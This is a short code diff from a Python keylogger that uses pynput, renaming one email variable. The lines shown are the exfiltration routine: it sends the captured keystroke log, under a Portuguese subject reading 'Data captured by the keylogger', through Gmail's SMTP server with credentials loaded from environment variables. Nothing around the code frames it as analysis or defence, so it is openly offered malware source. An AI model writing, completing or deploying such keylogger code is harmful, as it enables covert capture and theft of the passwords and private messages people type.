@@ -8,7 +8,7 @@ from pynput import keyboard
 
 load_dotenv()
 
-origin_email = os.getenv("MAIL_APPLICATION")
+recipient_email = os.getenv("MAIL_APPLICATION")
 destination_email = os.getenv("MAIL_APPLICATION")
 email_password = os.getenv("MAIL_PASSWORD")
 
@@ -20,12 +20,12 @@ def send_email():
     if log:
         msg = MIMEText(log)
         msg["SUBJECT"] = "Dados capturados pelo keylogger"
-        msg["From"] = origin_email
+        msg["From"] = recipient_email
         msg["To"] = destination_email
     try:
         server = smtplib.SMTP("smtp.gmail.com", 587)
         server.starttls()
-        server.login(origin_email, email_password)
+        server.login(recipient_email, email_password)
         server.send_message(msg)
 
     except Exception as e:
